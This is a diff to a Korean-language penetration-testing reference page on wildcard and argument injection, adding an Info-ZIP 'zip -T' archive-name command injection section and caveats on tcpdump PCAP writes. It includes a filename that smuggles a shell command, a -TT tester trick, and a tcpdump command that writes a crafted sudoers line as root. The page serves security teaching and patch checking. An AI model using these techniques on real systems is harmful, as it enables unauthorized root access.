@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> 와일드카드(일명 *글롭*) **인자 주입**은 권한이 높은 스크립트가 `tar`, `chown`, `rsync`, `zip`, `7z` 등의 유닉스 바이너리를 `*`와 같은 따옴표로 감싸지 않은 와일드카드와 함께 실행할 때 발생합니다.  
-> 셸은 바이너리를 실행하기 **전에** 와일드카드를 확장하므로, 작업 디렉터리에 파일을 만들 수 있는 공격자는 `-`로 시작하는 파일 이름을 만들어 해당 파일이 **데이터가 아닌 옵션으로** 해석되게 할 수 있으며, 임의의 플래그나 명령까지 사실상 끼워 넣을 수 있습니다.<sup>[[6]](#references)</sup>
-> 이 페이지에서는 2023~2025년에 유용한 주요 기법, 최신 연구, 현대적인 탐지 방법을 정리합니다.
+> 와일드카드(일명 *글로브*) **인수 주입**은 권한이 높은 스크립트가 `tar`, `chown`, `rsync`, `zip`, `7z` 같은 Unix 바이너리를 인용되지 않은 와일드카드 `*`와 함께 실행할 때 발생합니다.  
+> 셸은 바이너리를 실행하기 **전에** 와일드카드를 확장하므로, 작업 디렉터리에 파일을 만들 수 있는 공격자는 `-`로 시작하는 파일 이름을 만들어, 해당 이름이 **데이터가 아닌 옵션으로** 해석되도록 할 수 있으며, 임의의 플래그나 명령까지 효과적으로 몰래 끼워 넣을 수 있습니다.<sup>[[6]](#references)</sup>
+> 이 페이지에서는 유용한 원시 기법과 2026년까지의 최신 연구를 모았습니다.
+
+권한 있는 작업을 찾는 방법은 [cron 및 systemd 타이머](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md)를 참조하세요. 데몬별 rsync 노출 정보는 [rsync 침투 테스트](../../network-services-pentesting/873-pentesting-rsync.md)를 참조하세요.
 
 ## chown / chmod
 
@@ -107,7 +109,24 @@ root가 다음과 같은 명령을 실행하면:
 
 ## zip
 
-애플리케이션이 사용자가 제어하는 파일명을 `zip`에 전달할 때(와일드카드를 사용하거나 `--` 없이 이름을 나열하는 경우), 매우 실용적인 공격 수단 두 가지가 있습니다.<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Info-ZIP `zip -T`에서의 아카이브 이름 삽입
+
+권한이 있는 래퍼가 공격자가 지정한 이름의 아카이브를 `zip -T`로 **검사할 때**도 별도의 취약점이 발생합니다. 래퍼가 해당 이름을 따옴표로 묶인 하나의 인수로 전달하고 `*`를 확장하지 않더라도 마찬가지입니다. 영향을 받는 Unix용 Info-ZIP 빌드는 테스터를 호출하는 명령에 아카이브 경로명을 삽입합니다. 그러면 아카이브의 **파일 이름**에 있는 셸 메타문자는 아카이브 항목이나 삽입된 `-TT` 옵션이 아니라 래퍼의 권한으로 실행될 수 있습니다.<sup>[[19]](#references)[[20]](#references)</sup>
+
+설치된 패키지의 패치 적용 여부를 확인하세요. Debian은 `zip` 3.0-16에서 이 문제를 수정했으며, 공급업체가 백포트한 버전은 다를 수 있습니다. 최초 보고에서 macOS `zip` 빌드는 영향을 받지 않았습니다.<sup>[[19]](#references)[[21]](#references)</sup>
+
+영향을 받는 빌드에서 폐기 가능한 테스트 디렉터리를 사용하세요. 이 무해한 테스트는 셸 구문이 포함된 리터럴 파일 이름으로 아카이브를 만든 다음 `zip -T`로 검사합니다. 마커 파일은 테스터 명령이 셸에서 해석되었음을 보여 줍니다. 유효한 아카이브를 만드는 것 외에 아카이브 내용까지 제어할 **필요는 없습니다** .<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>옵션처럼 보이는 멤버 파일 이름
+
+애플리케이션이 사용자 제어 파일 이름을 `zip`에 전달할 때(와일드카드를 사용하거나 `--` 없이 이름을 열거하는 방식) 사용할 수 있는 다른 실용적인 기본 기법이 두 가지 있습니다. 이러한 기법은 아카이브 경로가 아니라 *멤버*로 전달되는 인수를 제어해야 합니다.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - 테스트 훅을 통한 RCE: `-T`는 “아카이브 테스트”를 활성화하고 `-TT <cmd>` 테스터를 임의의 프로그램으로 바꿉니다(긴 형식: `--unzip-command <cmd>`). `-`로 시작하는 파일명을 삽입할 수 있다면, 짧은 옵션 파싱이 작동하도록 플래그를 서로 다른 파일명으로 나누세요.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- `-r`을 통해 조작된 PCAP을 재생하여 임의의 내용을 씁니다(예: sudoers 행 추가).<sup>[[3]](#references)[[18]](#references)</sup>
+- `-r`을 통해 조작된 캡처 파일을 재생하여 PCAP 형식으로 구조화된 쓰기를 수행합니다. `-w` 출력에는 바이너리 PCAP 헤더가 포함되므로, **일반적인 임의 바이트를 정확히 쓰는 방법은 아닙니다** . sudoers와 같은 텍스트 소비자는 헤더를 잘못된 구문으로 거부하더라도 뒤에 오는 페이로드 행을 받아들일 수 있습니다. 이 쓰기에 의존하기 전에 해당 소비자의 동작을 확인하세요.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>정확한 ASCII 페이로드가 포함된 PCAP을 만들고 루트 권한으로 기록합니다</summary>
+<summary>sudoers 행이 포함된 PCAP 재생</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>참고 자료
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp` 매뉴얼](https://man.openbsd.org/scp)
 - [18] [tcpdump(8) 매뉴얼](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Info-ZIP 테스트 옵션 명령 삽입](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - Info-ZIP 테스트 옵션 명령 삽입 공개](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - Info-ZIP 명령어 삽입 취약점 수정](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
